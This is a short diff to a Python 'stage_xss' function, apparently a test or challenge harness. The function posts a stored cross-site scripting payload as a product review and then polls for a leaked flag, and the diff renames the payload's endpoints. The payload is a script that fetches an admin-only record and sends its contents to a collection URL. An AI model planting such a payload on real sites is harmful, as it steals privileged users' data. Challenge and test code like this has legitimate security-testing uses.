@@ -261,8 +261,8 @@ def stage_xss(chain):
     product = browser.get("/product/1")
     require(product.status == 200, f"product page failed with {product.status}")
     payload = (
-        "<script>fetch('/xss/admin-flag').then(r=>r.text())"
-        ".then(t=>fetch('/xss/leak?d='+encodeURIComponent(t)))</script>"
+        "<script>fetch('/reviews/admin-record').then(r=>r.text())"
+        ".then(t=>fetch('/reviews/collect?d='+encodeURIComponent(t)))</script>"
     )
     review = browser.post("/product/1/review", body=payload)
     require(review.status == 200, f"review post failed with {review.status}")
@@ -271,7 +271,7 @@ def stage_xss(chain):
     flag = None
     deadline = time.time() + 25
     while time.time() < deadline:
-        latest = browser.get("/xss/leak/latest")
+        latest = browser.get("/reviews/latest")
         flag = extract_flag(latest.body)
         if flag:
             break
